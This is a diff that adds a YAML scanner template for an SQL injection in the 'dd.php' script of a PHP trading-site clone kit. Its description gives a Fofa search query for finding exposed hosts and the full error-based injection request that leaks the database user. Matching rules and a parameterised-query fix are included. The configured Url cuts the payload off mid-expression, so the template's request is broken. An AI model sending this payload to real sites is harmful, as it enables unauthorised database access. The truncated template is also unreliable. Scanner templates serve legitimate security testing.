@@ -1,0 +1,108 @@
+Id:
+VulnIde: 'vuln-Tss-1242-2'
+Name: '仿转转交易猫?六合??带客服系统dd.php存在SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/dlmm/dd.php?ClickID='' AND GTID_SUBSET(CONCAT((MID((IFNULL(CAST(USER'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Fofa语法
+
+  header="Location: 
+  http://www.baidu.com"
+  && header="Cache-Control: no-store, no
+
+  cache, must-revalidate, post-check=0, pre-check=0"
+
+  漏洞POC
+
+  GET /dlmm/dd.php?ClickID=' AND GTID_SUBSET(CONCAT((MID((IFNULL(CAST(USER 
+
+  () AS NCHAR),0x20)),1))),9423)-- c HTTP/1.1 
+
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,i 
+
+  mage/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7 
+
+  Accept-Encoding: gzip, deflate, br, zstd 
+
+  Accept-Language: zh-CN,zh;q=0.9,ru;q=0.8,en;q=0.7 
+
+  Connection: keep-alive 
+
+  Cookie: PHPSESSID=bu8chm3gmcfutb01uaam0h49p1 
+
+  Host: 127.0.0.1 
+
+  Sec-Fetch-Dest: document 
+
+  Sec-Fetch-Mode: navigate 
+
+  Sec-Fetch-Site: cross-site 
+
+  Upgrade-Insecure-Requests: 1 
+
+  User-Agent: Mozilla/5.0 (Linux; Android 6.0; Nexus 5 Build/MRA58N) AppleWe 
+
+  bKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Mobile Safari/537.36 
+
+  sec-ch-ua: "Google Chrome";v="123", "Not:A-Brand";v="8", "Chromium";v="12 
+
+  3" 
+
+  sec-ch-ua-mobile: ?1 
+
+  sec-ch-ua-platform: "Android" 
+
+  sec-fetch-user: ?1
+
+  GET /dlmm/dl.php HTTP/1.1 
+
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,i 
+
+  mage/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7 
+
+
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-42313）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://www.baidu.com'
+PocType: yaml
+PocNum: 1
+Hash: ""
